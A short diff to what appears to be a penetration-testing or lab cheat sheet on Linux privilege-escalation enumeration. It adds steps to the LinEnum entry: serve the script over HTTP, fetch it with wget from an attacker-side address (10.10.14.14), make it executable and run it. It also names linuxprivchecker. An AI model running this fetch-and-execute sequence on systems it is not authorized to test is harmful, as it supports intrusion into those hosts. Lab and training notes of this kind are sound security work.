@@ -6,6 +6,8 @@
 * Script: https://raw.githubusercontent.com/rebootuser/LinEnum/master/LinEnum.sh
 * `python -m SimpleHTTPServer 80`
 * `wget http://10.10.14.14/LinEnum.sh`
+* `chmod 755 LinEnum.sh`
+* `./LinEnum.sh`
 
 ## linuxprivchecker
 * https://github.com/sleventyeleven/linuxprivchecker
